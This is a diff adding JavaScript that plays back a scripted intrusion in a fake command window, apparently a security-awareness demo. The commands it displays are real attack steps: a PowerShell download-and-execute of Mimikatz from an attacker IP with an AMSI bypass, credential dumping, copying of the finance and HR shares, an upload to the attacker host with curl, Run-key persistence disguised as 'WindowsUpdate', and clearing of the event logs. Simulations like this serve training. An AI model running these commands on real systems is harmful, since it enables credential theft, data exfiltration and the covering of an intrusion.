+    {cmd:'dir C:\\Users\\'+v+'\\Documents',output:[
+      ' Directory of C:\\Users\\'+v+'\\Documents','',
+      '09/10/2026  07:33    &lt;DIR&gt;          .',
+      '09/10/2026  07:33    &lt;DIR&gt;          ..',
+      '06/12/2026  09:00    &lt;DIR&gt;          Projects',
+      '09/05/2026  14:15           102,400 passwords.txt',
+      '08/20/2026  11:42         3,241,889 Strategic_Plan_2027.pdf',
+      '09/03/2026  08:50         1,587,200 Employee_Reviews_Q3.xlsx',
+      '07/30/2026  16:44           458,752 IT_Audit_Report.docx',
+      '               4 File(s)      5,390,241 bytes'
+    ]},
+    {cmd:'type C:\\Users\\'+v+'\\Documents\\passwords.txt',output:[
+      '# Saved passwords - DO NOT SHARE',
+      '# Last updated: 2026-09-05','',
+      'VPN Portal:     '+v+' / Summer2026!',
+      'SAP ERP:        '+v+' / '+(v.includes('.')?v.split('.')[1].charAt(0).toUpperCase()+v.split('.')[1].slice(1):v.charAt(0).toUpperCase()+v.slice(1))+'#SAP2025',
+      'Sharepoint:     '+v+' / C0rp2026$ecure',
+      'WiFi Corp:      CorpWifi-2026-Secure!',
+      'Admin portal:   '+admLogin+' / Winter2026!  (got from IT)',
+      'NAS backup:     backup_user / Bkp@2026Safe'
+    ],toast:{app:'Windows Firewall',title:'Incoming connection',msg:'A program is requesting inbound network access on port 4444',color:'#FFC107',delay:5000}},
+    {cmd:'powershell -ep bypass -c "IEX(New-Object Net.WebClient).DownloadString(\'http://'+aIP+'/tools/m.ps1\')"',output:[
+      'Downloading payload from remote server...',
+      'Invoke-Mimikatz loaded into memory.',
+      'AMSI bypass applied successfully.'
+    ]},
+    {cmd:'mimikatz.exe "privilege::debug" "sekurlsa::logonpasswords" exit',output:[
+      '',
+      '  .#####.   mimikatz 2.2.0 (x64) #19041',
+      ' .## ^ ##.  "A La Vie, A L\'Amour"',
+      ' ## / \\ ##  /* * *',
+      ' ## \\ / ##   Benjamin DELPY `gentilkiwi`',
+      ' \'## v ##\'   https://blog.gentilkiwi.com/mimikatz',
+      '  \'#####\'','',
+      'mimikatz(commandline) # privilege::debug',
+      'Privilege \'20\' OK','',
+      'mimikatz(commandline) # sekurlsa::logonpasswords','',
+      'Authentication Id : 0 ; 996',
+      'Session           : Service from 0',
+      'User Name         : '+v,
+      'Domain            : '+ds,
+      'Logon Server      : '+dc,
+      '         msv :',
+      '          [00000003] Primary',
+      '          * Username : '+v,
+      '          * Domain   : '+ds,
+      '          * NTLM     : 64f12cddaa88057e06a81b54e73b949b',
+      '          * SHA1     : a4f49c406510bdcab6824ee7c30fd852e0a2fa43','',
+      'Authentication Id : 0 ; 1247',
+      'Session           : Interactive from 2',
+      'User Name         : '+admLogin,
+      'Domain            : '+ds,
+      'Logon Server      : '+dc,
+      '         msv :',
+      '          [00000003] Primary',
+      '          * Username : '+admLogin,
+      '          * Domain   : '+ds,
+      '          * NTLM     : cc36cf7a8514893efccd332446158b1a',
+      '          * SHA1     : e4b952a07ea5b02c79a8c823bc5ac7e48f2dcf21',
+      '         wdigest :',
+      '          * Username : '+admLogin,
+      '          * Domain   : '+ds,
+      '          * Password : Winter2026!'
+    ],toast:{app:'OneDrive',title:'Sync paused',msg:'Sync has been paused due to unusual network activity',color:'#0078D4',delay:5000}},
+    {cmd:'net use \\\\'+fs+'\\Shared /user:'+d.split('.')[0]+'\\'+admLogin+' Winter2026!',output:[
+      'The command completed successfully.'
+    ]},
+    {cmd:'dir \\\\'+fs+'\\Shared\\Finance',output:[
+      ' Directory of \\\\'+fs+'\\Shared\\Finance','',
+      '09/10/2026  08:00    &lt;DIR&gt;          .',
+      '09/10/2026  08:00    &lt;DIR&gt;          ..',
+      '09/01/2026  14:22        14,227,456 accounts_payable_2026.xlsx',
+      '08/28/2026  09:33        67,821,568 bank_statements_Q1-Q3.pdf',
+      '09/05/2026  16:10         5,103,616 payroll_september_2026.xlsx',
+      '07/15/2026  11:00           892,928 wire_transfers_log.csv',
+      '06/30/2026  14:55       124,108,800 tax_returns_2025.zip',
+      '09/02/2026  08:22         8,445,952 revenue_by_region.xlsx',
+      '               6 File(s)    220,600,320 bytes'
+    ]},
+    {cmd:'xcopy \\\\'+fs+'\\Shared\\Finance\\*.* C:\\Temp\\exfil\\ /s /y /q',output:[
+      '6 File(s) copied'
+    ]},
+    {cmd:'xcopy \\\\'+fs+'\\Shared\\HR\\*.* C:\\Temp\\exfil\\ /s /y /q',output:[
+      'employee_master_list.xlsx',
+      'salary_bands_2026.xlsx',
+      'background_checks.zip',
+      'medical_claims_2026.csv',
+      '4 File(s) copied'
+    ],toast:{app:'Windows Security',title:'Action needed',msg:'Your IT administrator has limited access to some areas of this app',color:'#c42b1c',delay:6000}},
+    {cmd:'powershell Compress-Archive -Path C:\\Temp\\exfil -DestinationPath C:\\Temp\\data.zip -Force',output:[
+      ''
+    ],speed:25},
+    {cmd:'curl -X POST -F "file=@C:\\Temp\\data.zip" https://'+aIP+'/upload',output:[
+      '  % Total    % Received % Xferd  Average Speed   Time    Time     Time  Current',
+      '                                 Dload  Upload   Total   Spent    Left  Speed',
+      '100  467M  100    89  100  467M     12  63.2M  0:00:07  0:00:07 --:--:-- 68.4M',
+      '{"status":"received","size":"467MB","files":42}'
+    ]},
+    {cmd:'reg add "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run" /v "WindowsUpdate" /t REG_SZ /d "C:\\Temp\\beacon.exe" /f',output:[
+      'The operation completed successfully.'
+    ]},
+    {cmd:'wevtutil cl Security',output:['']},
+    {cmd:'wevtutil cl System',output:['']},
+    {cmd:'wevtutil cl Application',output:[''],final:true},
+  ]};
+}
+
+function openCmd(){
+  const win=$('cmd-win');
+  const tbCmd=$('tb-cmd');
+  win.style.display='flex';
+  tbCmd.style.display='flex';
+  tbCmd.classList.add('active');
+  startSafetyTimer();
+
+  const built=buildCommands();
+  setTimeout(()=>runSequence(built.prompt,built.commands,0),800);
+}
+
+function runSequence(P,cmds,idx){
+  if(idx>=cmds.length)return;
+  const c=cmds[idx];
+
+  if(c.toast){
+    setTimeout(()=>{
+      showToast(c.toast.app,c.toast.title,c.toast.msg,c.toast.color,c.toast.delay||5000);
+    },500);
+  }
+
+  runCmd(P,c.cmd,c.output,()=>{
+    if(c.final){
+      setTimeout(showFinal,1500);
+    }else{
+      setTimeout(()=>runSequence(P,cmds,idx+1),400+Math.random()*600);
+    }
+  },{speed:c.speed||30});
+}
+
+let simTimer=null;
+let allIntervals=[];
+const _origSetInterval=window.setInterval;
+window.setInterval=function(fn,ms){
+  const id=_origSetInterval(fn,ms);
+  allIntervals.push(id);
+  return id;
+};
+
+function showFinal(){
+  $('final-overlay').style.display='flex';
+  if(simTimer)clearTimeout(simTimer);
+  simTimer=setTimeout(restartSim,10000);
+}
+
+function restartSim(){
+  if(simTimer){clearTimeout(simTimer);simTimer=null;}
+  allIntervals.forEach(id=>clearInterval(id));
+  allIntervals=[];
+  $('final-overlay').style.display='none';
+  $('cmd-body').innerHTML='';
+  $('cmd-win').style.display='none';
+  const tbCmd=$('tb-cmd');
+  if(tbCmd){tbCmd.style.display='none';tbCmd.classList.remove('active');}
+  $('toasts').innerHTML='';
+  setTimeout(()=>{
+    openCmd();
+  },2500);
+}
+
+// Safety: if simulation takes more than 4 minutes without reaching final, force restart
+function startSafetyTimer(){
+  if(simTimer)clearTimeout(simTimer);
+  simTimer=setTimeout(()=>{
+    showFinal();
+  },240000);
+}
+
+})();
+</script>
+</body>
+</html>
